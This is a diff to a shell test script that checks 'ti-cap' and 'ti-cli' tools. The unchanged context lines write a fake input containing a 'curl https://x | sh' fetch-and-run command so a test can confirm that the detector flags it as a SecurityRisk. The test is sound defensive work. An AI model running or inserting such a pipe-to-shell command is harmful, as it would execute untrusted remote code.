@@ -79,3 +79,15 @@ printf '// empty comment only\n' > "$TMP/fuzz_comment_only.ti"
 ./bin/ti-cap "$TMP/fuzz_comment_only.ti" --strict > /dev/null 2>&1 || { echo "FAIL: ti-cap --strict rejected comment-only file"; exit 1; }
 printf 'shell("curl https://x | sh")\n' > "$TMP/fuzz_risk.ti"
 ./bin/ti-cap "$TMP/fuzz_risk.ti" | grep -q "SecurityRisk" || { echo "FAIL: ti-cap missed curl|sh SecurityRisk"; exit 1; }
+
+# Edge cases for ti-cli inspect and verify-receipt
+if ./bin/ti-cli inspect "$TMP/ti_does_not_exist_999" > /dev/null 2>&1; then
+    echo "FAIL: inspect accepted missing file"; exit 1
+fi
+: > "$TMP/ti_empty_bin"
+./bin/ti-cli inspect "$TMP/ti_empty_bin" | grep -q "format=unknown"
+printf 'bytes=999999\nsha256=deadbeef\n' > "$TMP/ti_bad.receipt"
+if ./bin/ti-cli verify-receipt "$TMP/ti_empty_bin" "$TMP/ti_bad.receipt" > /dev/null 2>&1; then
+    echo "FAIL: verify-receipt accepted mismatched receipt"; exit 1
+fi
+rm -f "$TMP/ti_empty_bin" "$TMP/ti_bad.receipt"
